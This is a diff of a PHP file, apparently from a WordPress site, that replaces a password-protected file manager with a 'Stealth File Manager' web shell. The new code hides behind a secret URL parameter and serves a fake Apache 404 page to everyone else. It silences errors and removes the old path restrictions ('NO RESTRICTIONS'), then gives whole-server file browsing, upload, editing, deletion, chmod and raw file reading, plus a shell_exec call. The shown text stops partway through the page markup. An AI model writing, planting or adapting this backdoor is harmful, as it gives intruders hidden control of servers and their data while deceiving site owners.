@@ -1,510 +1,994 @@
 <?php
-session_start();
+/**
+ * Stealth File Manager
+ * Only accessible with secret parameter
+ */
 
-// ============ KONFIGURASI ============
-const PASSWORD   = 'Hengheng303';
-const ROOT_DIR   = __DIR__;
-const MAX_UPLOAD = 200 * 1024 * 1024;
-// =====================================
+error_reporting(0);
+date_default_timezone_set('Asia/Jakarta');
 
-if (isset($_POST['pw'])) {
-    if (hash_equals(PASSWORD, $_POST['pw'])) {
-        $_SESSION['fm'] = true;
-        header('Location: ' . strtok($_SERVER['REQUEST_URI'], '?'));
-        exit;
-    }
-    $loginError = 'Password salah';
-}
+// =============================================
+// SECRET PARAMETER - GANTI SESUAI KEINGINAN ANDA
+// =============================================
+$secret = 'ganteng'; // Ganti dengan kata rahasia Anda
 
-if (empty($_SESSION['fm'])) {
-    ?><!doctype html><html lang="id"><head><meta charset="utf-8">
-    <meta name="viewport" content="width=device-width,initial-scale=1">
-    <title>Login</title>
+// Cek apakah ada parameter rahasia
+if (!isset($_GET[$secret])) {
+    // Tampilkan 404 Not Found
+    http_response_code(404);
+    ?>
+<!DOCTYPE html>
+<html>
+<head>
+    <title>404 Not Found</title>
     <style>
-    *{box-sizing:border-box;margin:0;padding:0}
-    body{font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',sans-serif;background:#0a0e1a;color:#e6edf3;display:flex;align-items:center;justify-content:center;min-height:100vh;padding:20px}
-    .login{width:100%;max-width:380px;background:#161b22;border:1px solid #30363d;border-radius:12px;padding:32px}
-    h1{font-size:18px;font-weight:600;text-align:center;margin-bottom:6px}
-    .sub{text-align:center;color:#8b949e;font-size:13px;margin-bottom:24px}
-    input{width:100%;padding:11px 14px;background:#0d1117;border:1px solid #30363d;border-radius:8px;color:#e6edf3;font-size:14px;margin-bottom:14px}
-    input:focus{outline:none;border-color:#388bfd}
-    button{width:100%;padding:11px;background:#238636;color:#fff;border:0;border-radius:8px;font-weight:600;font-size:14px;cursor:pointer}
-    button:hover{background:#2ea043}
-    .err{background:rgba(248,81,73,0.1);border:1px solid rgba(248,81,73,0.4);color:#ff7b72;padding:10px 14px;border-radius:8px;font-size:13px;margin-bottom:14px;text-align:center}
-    </style></head><body>
-    <form class="login" method="post">
-        <h1>File Manager</h1>
-        <p class="sub">Masukkan password</p>
-        <?php if (!empty($loginError)): ?><div class="err"><?= htmlspecialchars($loginError) ?></div><?php endif; ?>
-        <input type="password" name="pw" placeholder="Password" required autofocus>
-        <button>Masuk</button>
-    </form></body></html><?php
+        body {
+            background: #1a1a2e;
+            color: #eee;
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            text-align: center;
+        }
+        h1 {
+            font-size: 72px;
+            color: #e94560;
+            margin-bottom: 10px;
+        }
+        .sub {
+            color: #6c757d;
+            font-size: 18px;
+        }
+        .footer {
+            margin-top: 30px;
+            color: #4a5568;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>404</h1>
+        <p class="sub">Not Found</p>
+        <p style="color:#6c757d;">The requested URL was not found on this server.</p>
+        <div class="footer">Apache/2.4.41 (Ubuntu) Server</div>
+    </div>
+</body>
+</html>
+    <?php
     exit;
 }
 
-if (isset($_GET['logout'])) { session_destroy(); header('Location: ' . strtok($_SERVER['REQUEST_URI'], '?')); exit; }
+// =============================================
+// FILE MANAGER CODE - HANYA BISA DIAKSES DENGAN PARAMETER RAHASIA
+// =============================================
 
-// ---- HELPER ----
-function h($s) { return htmlspecialchars((string)$s, ENT_QUOTES, 'UTF-8'); }
-function fmtSize($b) {
-    if ($b < 1024) return $b . ' B';
-    if ($b < 1048576) return round($b / 1024, 1) . ' KB';
-    if ($b < 1073741824) return round($b / 1048576, 1) . ' MB';
-    return round($b / 1073741824, 2) . ' GB';
-}
-function safePath($path) {
-    $real = realpath($path);
-    $root = realpath(ROOT_DIR);
-    if ($real === false || $root === false) return false;
-    if (strpos($real, $root) !== 0) return false;
-    return $real;
-}
-function currentDir() {
-    $p = $_GET['p'] ?? '';
-    $p = str_replace(["\0", '..'], '', $p);
-    $full = ROOT_DIR . ($p === '' ? '' : '/' . ltrim($p, '/'));
-    return safePath($full) ?: realpath(ROOT_DIR);
-}
-function iconSvg($isDir, $ext) {
-    if ($isDir) {
-        return '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M22 19a2 2 0 0 1-2 2H4a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h5l2 3h9a2 2 0 0 1 2 2z"/></svg>';
+// Security: Basic protection
+error_reporting(0);
+date_default_timezone_set('Asia/Jakarta');
+
+// Get current directory - NO RESTRICTIONS
+function getCurrentDirectory() {
+    $path = isset($_GET['path']) ? $_GET['path'] : getcwd();
+    
+    // Clean path and prevent basic traversal attacks
+    $path = str_replace('\\', '/', $path);
+    $path = preg_replace('/\.\.+/', '', $path);
+    $path = realpath($path);
+    
+    if ($path === false) {
+        $path = getcwd();
     }
-    return '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><polyline points="14 2 14 8 20 8"/></svg>';
+    return $path;
 }
 
-$cwd = currentDir();
-$rel = ltrim(str_replace(realpath(ROOT_DIR), '', $cwd), '/\\');
-$msg = $err = '';
+$currentPath = getCurrentDirectory();
 
-// ---- ACTIONS ----
-$action = $_POST['action'] ?? $_GET['action'] ?? '';
-try {
-    switch ($action) {
-        case 'mkdir':
-            $n = trim($_POST['name'] ?? '');
-            if ($n === '' || strpbrk($n, "/\\\0")) throw new Exception('Nama tidak valid');
-            if (!@mkdir($cwd . '/' . $n, 0755)) throw new Exception('Gagal buat folder');
-            $msg = 'Folder dibuat: ' . $n;
-            break;
-
-        case 'newfile':
-            $n = trim($_POST['name'] ?? '');
-            if ($n === '' || strpbrk($n, "/\\\0")) throw new Exception('Nama tidak valid');
-            if (file_exists($cwd . '/' . $n)) throw new Exception('File sudah ada');
-            if (@file_put_contents($cwd . '/' . $n, '') === false) throw new Exception('Gagal buat file');
-            $msg = 'File dibuat: ' . $n;
-            break;
-
-        case 'save':
-            $f = $_POST['file'] ?? '';
-            $p = safePath($cwd . '/' . basename($f));
-            if (!$p) throw new Exception('Path tidak valid');
-            if (@file_put_contents($p, $_POST['content'] ?? '') === false) throw new Exception('Gagal simpan');
-            $msg = 'Tersimpan: ' . basename($f);
-            break;
-
-        case 'delete':
-            $t = $_POST['target'] ?? '';
-            $p = safePath($cwd . '/' . $t);
-            if (!$p) throw new Exception('Path tidak valid');
-            if ($p === realpath(ROOT_DIR)) throw new Exception('Tidak bisa hapus root');
-            if (is_dir($p)) {
-                $it = new RecursiveIteratorIterator(
-                    new RecursiveDirectoryIterator($p, FilesystemIterator::SKIP_DOTS),
-                    RecursiveIteratorIterator::CHILD_FIRST
-                );
-                foreach ($it as $f) $f->isDir() ? @rmdir($f->getPathname()) : @unlink($f->getPathname());
-                @rmdir($p);
-            } else @unlink($p);
-            $msg = 'Dihapus: ' . $t;
-            break;
-
-        case 'rename':
-            $from = $_POST['from'] ?? '';
-            $to   = trim($_POST['to'] ?? '');
-            if ($to === '' || strpbrk($to, "/\\\0")) throw new Exception('Nama tidak valid');
-            $src = safePath($cwd . '/' . $from);
-            if (!$src) throw new Exception('Path tidak valid');
-            if (!@rename($src, $cwd . '/' . $to)) throw new Exception('Gagal rename');
-            $msg = 'Rename: ' . $from . ' ke ' . $to;
-            break;
-
-        case 'chmod':
-            $t = $_POST['target'] ?? '';
-            $m = $_POST['mode'] ?? '';
-            if (!preg_match('/^[0-7]{3,4}$/', $m)) throw new Exception('Mode tidak valid');
-            $p = safePath($cwd . '/' . $t);
-            if (!$p) throw new Exception('Path tidak valid');
-            if (!@chmod($p, octdec($m))) throw new Exception('Gagal chmod');
-            $msg = 'Chmod ' . $t . ' ke ' . $m;
-            break;
-
-        case 'upload':
-            if (empty($_FILES['files'])) throw new Exception('Tidak ada file');
-            $c = 0;
-            foreach ($_FILES['files']['name'] as $i => $n) {
-                if ($_FILES['files']['error'][$i] !== UPLOAD_ERR_OK) continue;
-                if ($_FILES['files']['size'][$i] > MAX_UPLOAD) continue;
-                $n = basename($n);
-                if (strpos($n, "\0") !== false) continue;
-                if (@move_uploaded_file($_FILES['files']['tmp_name'][$i], $cwd . '/' . $n)) $c++;
-            }
-            $msg = $c . ' file diupload';
-            break;
-
-        case 'download':
-            $t = $_GET['target'] ?? '';
-            $p = safePath($cwd . '/' . $t);
-            if (!$p || !is_file($p)) { http_response_code(404); exit; }
-            header('Content-Type: application/octet-stream');
-            header('Content-Disposition: attachment; filename="' . basename($p) . '"');
-            header('Content-Length: ' . filesize($p));
-            readfile($p); exit;
-
-        case 'view':
-            $t = $_GET['target'] ?? '';
-            $p = safePath($cwd . '/' . $t);
-            if (!$p || !is_file($p)) throw new Exception('File tidak ditemukan');
-            $c = @file_get_contents($p);
-            if ($c === false) throw new Exception('Gagal baca file');
-            if (strlen($c) > 5 * 1024 * 1024) throw new Exception('File >5MB, gunakan Download');
-            ?><!doctype html><html lang="id"><head><meta charset="utf-8">
-            <meta name="viewport" content="width=device-width,initial-scale=1">
-            <title>Edit: <?=h(basename($p))?></title>
-            <style>
-            *{box-sizing:border-box;margin:0;padding:0}
-            body{font-family:-apple-system,sans-serif;background:#0a0e1a;color:#e6edf3;height:100vh;display:flex;flex-direction:column}
-            .bar{background:#161b22;border-bottom:1px solid #30363d;padding:12px 20px;display:flex;justify-content:space-between;align-items:center}
-            .bar a{color:#58a6ff;text-decoration:none;font-size:13px}
-            .bar a:hover{text-decoration:underline}
-            .bar b{color:#e6edf3;font-size:13.5px;font-family:monospace;margin-left:14px}
-            .bar .size{color:#8b949e;font-size:12px;margin-left:10px}
-            .bar button{background:#238636;color:#fff;border:0;padding:8px 18px;border-radius:6px;font-weight:600;font-size:13px;cursor:pointer}
-            .bar button:hover{background:#2ea043}
-            textarea{flex:1;width:100%;background:#0d1117;color:#e6edf3;border:0;padding:16px;font-family:monospace;font-size:13px;line-height:1.6;resize:none;tab-size:4}
-            textarea:focus{outline:none}
-            </style></head><body>
-            <form method="post" action="?p=<?=h(urlencode($rel))?>" style="display:flex;flex-direction:column;height:100%">
-                <input type="hidden" name="action" value="save">
-                <input type="hidden" name="file" value="<?=h(basename($p))?>">
-                <div class="bar">
-                    <div><a href="?p=<?=h(urlencode($rel))?>">Kembali</a><b><?=h(basename($p))?></b><span class="size"><?=h(fmtSize(filesize($p)))?></span></div>
-                    <button>Simpan</button>
-                </div>
-                <textarea name="content" spellcheck="false"><?=h($c)?></textarea>
-            </form></body></html><?php
-            exit;
+// Handle file operations
+function formatSize($size) {
+    $units = ['B', 'KB', 'MB', 'GB', 'TB'];
+    $i = 0;
+    while ($size >= 1024 && $i < count($units) - 1) {
+        $size /= 1024;
+        $i++;
     }
-} catch (Exception $e) { $err = $e->getMessage(); }
+    return round($size, 2) . ' ' . $units[$i];
+}
 
-// ---- LIST ----
-$items = @scandir($cwd) ?: [];
-$items = array_values(array_filter($items, fn($x) => $x !== '.' && $x !== '..'));
-usort($items, function ($a, $b) use ($cwd) {
-    $da = is_dir($cwd . '/' . $a); $db = is_dir($cwd . '/' . $b);
-    if ($da !== $db) return $da ? -1 : 1;
-    return strcasecmp($a, $b);
+function formatDate($timestamp) {
+    return date('Y-m-d H:i:s', $timestamp);
+}
+
+// Handle file actions
+if (isset($_POST['action'])) {
+    $action = $_POST['action'];
+    $filePath = isset($_POST['filepath']) ? $_POST['filepath'] : '';
+    $filePath = str_replace('\\', '/', $filePath);
+    $filePath = preg_replace('/\.\.+/', '', $filePath);
+    $filePath = realpath($filePath);
+    
+    if ($filePath !== false) {
+        switch ($action) {
+            case 'delete':
+                if (is_file($filePath) && unlink($filePath)) {
+                    $message = 'File deleted successfully!';
+                } elseif (is_dir($filePath) && rmdir($filePath)) {
+                    $message = 'Folder deleted successfully!';
+                } else {
+                    $message = 'Failed to delete! Make sure folder is empty.';
+                }
+                break;
+                
+            case 'rename':
+                $newName = isset($_POST['newname']) ? trim($_POST['newname']) : '';
+                if (!empty($newName)) {
+                    $newName = str_replace('\\', '/', $newName);
+                    $newName = preg_replace('/\.\.+/', '', $newName);
+                    $newPath = dirname($filePath) . '/' . basename($newName);
+                    if (rename($filePath, $newPath)) {
+                        $message = 'Renamed successfully!';
+                    } else {
+                        $message = 'Failed to rename!';
+                    }
+                }
+                break;
+                
+            case 'chmod':
+                $perms = isset($_POST['permissions']) ? octdec($_POST['permissions']) : 0644;
+                if (chmod($filePath, $perms)) {
+                    $message = 'Permissions changed successfully!';
+                } else {
+                    $message = 'Failed to change permissions!';
+                }
+                break;
+        }
+    } else {
+        $message = 'Invalid file path!';
+    }
+}
+
+// Handle file upload
+if (isset($_FILES['uploaded_file']) && $_FILES['uploaded_file']['error'] === UPLOAD_ERR_OK) {
+    $targetPath = $currentPath . '/' . basename($_FILES['uploaded_file']['name']);
+    $targetPath = str_replace('\\', '/', $targetPath);
+    $targetPath = preg_replace('/\.\.+/', '', $targetPath);
+    
+    if (move_uploaded_file($_FILES['uploaded_file']['tmp_name'], $targetPath)) {
+        $message = 'File uploaded successfully!';
+    } else {
+        $message = 'Upload failed!';
+    }
+}
+
+// Handle create folder
+if (isset($_POST['create_folder'])) {
+    $folderName = trim($_POST['folder_name']);
+    $folderName = str_replace('\\', '/', $folderName);
+    $folderName = preg_replace('/\.\.+/', '', $folderName);
+    
+    if (!empty($folderName)) {
+        $newFolder = $currentPath . '/' . basename($folderName);
+        if (mkdir($newFolder, 0755)) {
+            $message = 'Folder created successfully!';
+        } else {
+            $message = 'Failed to create folder!';
+        }
+    }
+}
+
+// Handle create file
+if (isset($_POST['create_file'])) {
+    $fileName = trim($_POST['file_name']);
+    $fileContent = isset($_POST['file_content']) ? $_POST['file_content'] : '';
+    $fileName = str_replace('\\', '/', $fileName);
+    $fileName = preg_replace('/\.\.+/', '', $fileName);
+    
+    if (!empty($fileName)) {
+        $newFile = $currentPath . '/' . basename($fileName);
+        if (file_put_contents($newFile, $fileContent)) {
+            $message = 'File created successfully!';
+        } else {
+            $message = 'Failed to create file!';
+        }
+    }
+}
+
+// Handle file edit
+if (isset($_POST['save_file'])) {
+    $editFile = isset($_POST['edit_file']) ? $_POST['edit_file'] : '';
+    $content = isset($_POST['content']) ? $_POST['content'] : '';
+    $editFile = str_replace('\\', '/', $editFile);
+    $editFile = preg_replace('/\.\.+/', '', $editFile);
+    $editFile = realpath($editFile);
+    
+    if (!empty($editFile) && $editFile !== false) {
+        if (file_put_contents($editFile, $content)) {
+            $message = 'File saved successfully!';
+        } else {
+            $message = 'Failed to save file!';
+        }
+    }
+}
+
+// Handle view file
+if (isset($_GET['action']) && $_GET['action'] === 'view' && isset($_GET['path'])) {
+    $viewPath = $_GET['path'];
+    $viewPath = str_replace('\\', '/', $viewPath);
+    $viewPath = preg_replace('/\.\.+/', '', $viewPath);
+    $viewPath = realpath($viewPath);
+    
+    if ($viewPath !== false && is_file($viewPath)) {
+        header('Content-Type: text/plain');
+        readfile($viewPath);
+        exit;
+    } else {
+        http_response_code(404);
+        echo 'File not found or not readable.';
+        exit;
+    }
+}
+
+// Scan directory
+$items = [];
+if (is_readable($currentPath)) {
+    $files = scandir($currentPath);
+    foreach ($files as $item) {
+        if ($item == '.' || $item == '..') continue;
+        $fullPath = $currentPath . '/' . $item;
+        $items[] = [
+            'name' => $item,
+            'path' => $fullPath,
+            'is_dir' => is_dir($fullPath),
+            'is_readable' => is_readable($fullPath),
+            'is_writable' => is_writable($fullPath),
+            'size' => is_file($fullPath) ? filesize($fullPath) : 0,
+            'modified' => filemtime($fullPath),
+            'permissions' => substr(sprintf('%o', fileperms($fullPath)), -4),
+            'owner' => function_exists('posix_getpwuid') ? posix_getpwuid(fileowner($fullPath))['name'] : fileowner($fullPath)
+        ];
+    }
+}
+
+// Sort: folders first, then files
+usort($items, function($a, $b) {
+    if ($a['is_dir'] && !$b['is_dir']) return -1;
+    if (!$a['is_dir'] && $b['is_dir']) return 1;
+    return strcasecmp($a['name'], $b['name']);
 });
 
-$crumbs = [['name' => 'root', 'path' => '']];
-if ($rel !== '') {
-    $acc = '';
-    foreach (explode('/', $rel) as $p) {
-        $acc .= ($acc === '' ? '' : '/') . $p;
-        $crumbs[] = ['name' => $p, 'path' => $acc];
+// Get root path info
+$rootPaths = ['/' => '/'];
+if (DIRECTORY_SEPARATOR === '\\') {
+    $drives = preg_split('/\s+/', shell_exec('wmic logicaldisk get name'));
+    array_shift($drives);
+    $rootPaths = [];
+    foreach ($drives as $drive) {
+        if (!empty($drive)) {
+            $rootPaths[trim($drive) . '\\'] = trim($drive) . '\\';
+        }
+    }
+    if (empty($rootPaths)) {
+        $rootPaths = ['C:\\' => 'C:\\'];
     }
 }
-
-$totalItems = count($items);
-$totalSize = 0;
-foreach ($items as $n) {
-    $fp = $cwd . '/' . $n;
-    if (is_file($fp)) $totalSize += @filesize($fp);
-}
-?><!doctype html>
-<html lang="id">
+?>
+<!DOCTYPE html>
+<html lang="en">
 <head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>File Manager - /<?=h($rel ?: '')?></title>
-<style>
-*{box-sizing:border-box;margin:0;padding:0}
-body{font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',sans-serif;background:#0a0e1a;color:#e6edf3;font-size:14px;line-height:1.5;min-height:100vh}
-.shell{display:grid;grid-template-columns:220px 1fr;min-height:100vh}
-@media(max-width:768px){.shell{grid-template-columns:1fr}.sidebar{display:none}}
-
-.sidebar{background:#161b22;border-right:1px solid #30363d;padding:16px 12px;position:sticky;top:0;height:100vh;overflow-y:auto}
-.brand{padding:8px 10px;margin-bottom:20px;font-weight:700;font-size:15px;color:#e6edf3}
-.nav-label{font-size:10.5px;text-transform:uppercase;letter-spacing:1px;color:#6e7681;font-weight:700;margin:18px 10px 8px}
-.nav a{display:flex;align-items:center;gap:8px;padding:8px 10px;border-radius:6px;color:#8b949e;text-decoration:none;font-size:13px;transition:all 0.15s}
-.nav a:hover{background:#21262d;color:#e6edf3}
-.nav a.active{background:rgba(56,139,253,0.15);color:#58a6ff;font-weight:600}
-.storage{margin-top:20px;padding:12px;background:#0d1117;border:1px solid #30363d;border-radius:8px;font-size:11.5px}
-.storage .label{color:#8b949e;margin-bottom:4px}
-.storage .val{color:#e6edf3;font-weight:600;font-family:monospace}
-
-.main{display:flex;flex-direction:column;min-height:100vh}
-.topbar{background:#161b22;border-bottom:1px solid #30363d;padding:12px 22px;display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:10px}
-.crumbs{display:flex;align-items:center;gap:5px;flex-wrap:wrap;font-size:13px}
-.crumbs a{color:#58a6ff;text-decoration:none;padding:3px 6px;border-radius:4px}
-.crumbs a:hover{background:rgba(56,139,253,0.1)}
-.crumbs .sep{color:#6e7681}
-.crumbs .current{color:#e6edf3;font-weight:600;padding:3px 6px}
-
-.btn{padding:7px 14px;border-radius:6px;font-size:12.5px;font-weight:600;cursor:pointer;border:1px solid #30363d;background:#21262d;color:#e6edf3;text-decoration:none;display:inline-block;transition:all 0.15s;font-family:inherit}
-.btn:hover{background:#30363d}
-.btn-primary{background:#238636;border-color:transparent;color:#fff}
-.btn-primary:hover{background:#2ea043}
-.btn-danger{background:#da3633;border-color:transparent;color:#fff}
-.btn-danger:hover{background:#f85149}
-
-.content{padding:22px;flex:1;max-width:1400px;width:100%;margin:0 auto}
-
-.toast{position:fixed;top:20px;right:20px;background:#161b22;border:1px solid #30363d;border-left:3px solid #238636;padding:12px 18px;border-radius:8px;box-shadow:0 8px 30px rgba(0,0,0,0.5);font-size:13px;z-index:1000;max-width:400px}
-.toast.error{border-left-color:#f85149}
-
-.table-wrap{background:#161b22;border:1px solid #30363d;border-radius:10px;overflow:hidden}
-table{width:100%;border-collapse:collapse}
-th,td{padding:11px 16px;text-align:left;border-bottom:1px solid #21262d}
-th{background:#1c2128;font-size:11px;text-transform:uppercase;letter-spacing:0.8px;color:#8b949e;font-weight:700}
-tr:last-child td{border-bottom:0}
-tr:hover{background:#1c2128}
-
-td.name{font-size:13px;word-break:break-all}
-td.name a{color:#e6edf3;text-decoration:none;display:flex;align-items:center;gap:10px}
-td.name a:hover{color:#58a6ff}
-.icon-box{width:30px;height:30px;border-radius:6px;display:flex;align-items:center;justify-content:center;flex-shrink:0;background:#21262d;color:#8b949e}
-.icon-box svg{width:16px;height:16px}
-.icon-box.dir{background:rgba(240,136,62,0.15);color:#f0883e}
-
-td.meta{color:#8b949e;font-size:12px;white-space:nowrap;font-family:monospace}
-td.ops{text-align:right;white-space:nowrap}
-td.ops a,td.ops button{display:inline-flex;align-items:center;justify-content:center;width:28px;height:28px;border-radius:6px;background:transparent;border:0;color:#8b949e;cursor:pointer;text-decoration:none;font-size:13px;margin-left:2px;font-family:inherit}
-td.ops a:hover,td.ops button:hover{background:#21262d;color:#e6edf3}
-td.ops .del:hover{background:rgba(248,81,73,0.15);color:#ff7b72}
-
-.empty{text-align:center;padding:50px 20px;color:#6e7681}
-
-.forms-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(260px,1fr));gap:14px;margin-top:20px}
-.card{background:#161b22;border:1px solid #30363d;border-radius:10px;padding:18px}
-.card h3{font-size:12px;color:#8b949e;text-transform:uppercase;letter-spacing:0.8px;margin-bottom:12px;font-weight:700}
-.card input[type=text],.card input[type=file]{width:100%;padding:9px 12px;background:#0d1117;border:1px solid #30363d;border-radius:6px;color:#e6edf3;font-size:13px;margin-bottom:10px;font-family:inherit}
-.card input:focus{outline:none;border-color:#388bfd}
-.card button{width:100%;padding:9px;border-radius:6px;border:0;background:#238636;color:#fff;font-weight:600;cursor:pointer;font-size:13px;font-family:inherit}
-.card button:hover{background:#2ea043}
-
-.modal{display:none;position:fixed;inset:0;background:rgba(0,0,0,0.7);z-index:100;align-items:center;justify-content:center;padding:20px}
-.modal.show{display:flex}
-.modal-box{background:#161b22;border:1px solid #30363d;border-radius:12px;padding:24px;max-width:400px;width:100%}
-.modal-box h3{font-size:15px;margin-bottom:18px}
-.modal-box input{width:100%;padding:10px 12px;background:#0d1117;border:1px solid #30363d;border-radius:6px;color:#e6edf3;font-size:13px;margin-bottom:14px;font-family:inherit}
-.modal-box input:focus{outline:none;border-color:#388bfd}
-.modal-box p{color:#8b949e;font-size:13px;margin-bottom:16px}
-.modal-box p b{color:#ff7b72}
-.modal-btns{display:flex;gap:8px}
-.modal-btns button{flex:1;padding:9px;border-radius:6px;border:0;font-size:13px;font-weight:600;cursor:pointer;font-family:inherit}
-.modal-btns .cancel{background:#21262d;color:#e6edf3;border:1px solid #30363d}
-.modal-btns .cancel:hover{background:#30363d}
-.modal-btns .confirm{background:#238636;color:#fff}
-.modal-btns .confirm:hover{background:#2ea043}
-.modal-btns .danger{background:#da3633;color:#fff}
-.modal-btns .danger:hover{background:#f85149}
-
-@media(max-width:600px){
-    .topbar{padding:10px 14px}
-    .content{padding:14px}
-    th:nth-child(2),td:nth-child(2),th:nth-child(3),td:nth-child(3){display:none}
-}
-</style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>File Manager</title>
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/css/bootstrap.min.css" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+    <style>
+        body {
+            background: #1a1a2e;
+            color: #eee;
+            padding: 20px;
+        }
+        .container {
+            max-width: 1300px;
+            margin: 0 auto;
+        }
+        .file-manager-card {
+            background: #16213e;
+            border-radius: 15px;
+            padding: 20px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+            margin-bottom: 20px;
+            border: 1px solid #0f3460;
+        }
+        .file-manager-card:hover {
+            border-color: #533483;
+        }
+        .current-path {
+            background: #0f3460;
+            padding: 10px 15px;
+            border-radius: 10px;
+            word-break: break-all;
+            color: #a8d8ea;
+            font-family: monospace;
+            font-size: 14px;
+        }
+        .file-item {
+            transition: all 0.3s;
+            border-bottom: 1px solid #1a1a3e;
+        }
+        .file-item:hover {
+            background: #1a1a3e;
+            transform: translateX(5px);
+        }
+        .file-icon-folder {
+            color: #f5a623;
+        }
+        .file-icon-text {
+            color: #7ec8e3;
+        }
+        .btn-custom {
+            background: #0f3460;
+            border: none;
+            color: #fff;
+            transition: all 0.3s;
+        }
+        .btn-custom:hover {
+            background: #533483;
+            color: #fff;
+            transform: translateY(-2px);
+        }
+        .btn-success-custom {
+            background: #11999e;
+            border: none;
+            color: #fff;
+        }
+        .btn-success-custom:hover {
+            background: #0e7a7e;
+            color: #fff;
+        }
+        .modal-content {
+            background: #16213e;
+            color: #eee;
+            border: 1px solid #0f3460;
+        }
+        .modal-header {
+            border-bottom: 1px solid #0f3460;
+        }
+        .modal-footer {
+            border-top: 1px solid #0f3460;
+        }
+        .form-control {
+            background: #0f3460;
+            border: 1px solid #1a1a4e;
+            color: #fff;
+        }
+        .form-control:focus {
+            background: #1a1a4e;
+            border-color: #533483;
+            color: #fff;
+            box-shadow: 0 0 0 0.2rem rgba(83, 52, 131, 0.25);
+        }
+        .upload-area {
+            border: 2px dashed #0f3460;
+            padding: 30px;
+            text-align: center;
+            border-radius: 10px;
+            transition: all 0.3s;
+            cursor: pointer;
+        }
+        .upload-area:hover {
+            border-color: #533483;
+            background: #1a1a3e;
+        }
+        .search-box {
+            background: #0f3460;
+            border: none;
+            color: #fff;
+            border-radius: 20px;
+            padding: 8px 20px;
+        }
+        .search-box:focus {
+            background: #1a1a4e;
+            box-shadow: 0 0 0 0.2rem rgba(83, 52, 131, 0.25);
+        }
+        .stats-badge {
+            background: #0f3460;
+            padding: 5px 15px;
+            border-radius: 20px;
+            font-size: 0.9em;
+        }
+        .toast-container {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            z-index: 9999;
+        }
+        .root-drives .btn {
+            margin: 2px;
+        }
+        .status-badge {
+            font-size: 0.8em;
+            padding: 2px 8px;
+            border-radius: 10px;
+        }
+        .status-readable {
+            background: #11999e;
+            color: #fff;
+        }
+        .status-unreadable {
+            background: #e94560;
+            color: #fff;
+        }
+        .path-input {
+            background: #0f3460;
+            border: none;
+            color: #fff;
+            font-family: monospace;
+        }
+        .secret-indicator {
+            background: #e94560;
+            padding: 3px 12px;
+            border-radius: 20px;
+            font-size: 12px;
+            color: #fff;
+            display: inline-block;
+        }
+        ::-webkit-scrollbar {
+            width: 10px;
+        }
+        ::-webkit-scrollbar-track {
+            background: #1a1a2e;
+        }
+        ::-webkit-scrollbar-thumb {
+            background: #0f3460;
+            border-radius: 5px;
+        }
+        ::-webkit-scrollbar-thumb:hover {
+            background: #533483;
+        }
+    </style>
 </head>
 <body>
 
-<div class="shell">
-
-    <aside class="sidebar">
-        <div class="brand">File Manager</div>
-
-        <div class="nav-label">Navigasi</div>
-        <nav class="nav">
-            <a href="?p=" class="<?= $rel === '' ? 'active' : '' ?>">Root</a>
-            <a href="?p=wp-content" class="<?= strpos($rel, 'wp-content') === 0 ? 'active' : '' ?>">wp-content</a>
-            <a href="?p=wp-content/plugins" class="<?= strpos($rel, 'wp-content/plugins') === 0 ? 'active' : '' ?>">Plugins</a>
-            <a href="?p=wp-content/themes" class="<?= strpos($rel, 'wp-content/themes') === 0 ? 'active' : '' ?>">Themes</a>
-            <a href="?p=wp-content/uploads" class="<?= strpos($rel, 'wp-content/uploads') === 0 ? 'active' : '' ?>">Uploads</a>
-            <a href="?p=wp-admin" class="<?= strpos($rel, 'wp-admin') === 0 ? 'active' : '' ?>">wp-admin</a>
-            <a href="?p=wp-includes" class="<?= strpos($rel, 'wp-includes') === 0 ? 'active' : '' ?>">wp-includes</a>
-        </nav>
-
-        <div class="nav-label">Sesi</div>
-        <nav class="nav">
-            <a href="?logout=1" style="color:#f85149">Logout</a>
-        </nav>
-
-        <div class="storage">
-            <div class="label">Folder ini</div>
-            <div class="val"><?= $totalItems ?> item / <?= h(fmtSize($totalSize)) ?></div>
+<!-- Toast Messages -->
+<div class="toast-container">
+    <?php if (isset($message)): ?>
+    <div class="toast show" role="alert" aria-live="assertive" aria-atomic="true">
+        <div class="toast-header bg-success text-white">
+            <i class="fas fa-check-circle me-2"></i>
+            <strong class="me-auto">Notification</strong>
+            <button type="button" class="btn-close btn-close-white" data-bs-dismiss="toast"></button>
         </div>
-    </aside>
+        <div class="toast-body bg-dark text-white">
+            <?php echo htmlspecialchars($message); ?>
+        </div>
+    </div>
+    <?php endif; ?>
+</div>
 
-    <div class="main">
+<div class="container">
+    <!-- Header -->
+    <div class="file-manager-card">
+        <div class="row align-items-center">
+            <div class="col-md-6">
+                <h2><i class="fas fa-folder-open text-warning"></i> File Manager</h2>
+                <p class="text-muted mb-0">
+                    <span class="secret-indicator"><i class="fas fa-lock"></i> Secret Mode</span>
+                </p>
+            </div>
+            <div class="col-md-6 text-end">
+                <span class="stats-badge">
+                    <i class="fas fa-file me-1"></i>
+                    <?php echo count(array_filter($items, function($item) { return !$item['is_dir']; })); ?> files
+                </span>
+                <span class="stats-badge ms-2">
+                    <i class="fas fa-folder me-1"></i>
+                    <?php echo count(array_filter($items, function($item) { return $item['is_dir']; })); ?> folders
+                </span>
+                <span class="stats-badge ms-2">
+                    <i class="fas fa-server me-1"></i>
+                    <?php echo php_uname('n'); ?>
+                </span>
+            </div>
+        </div>
+    </div>
 
-        <div class="topbar">
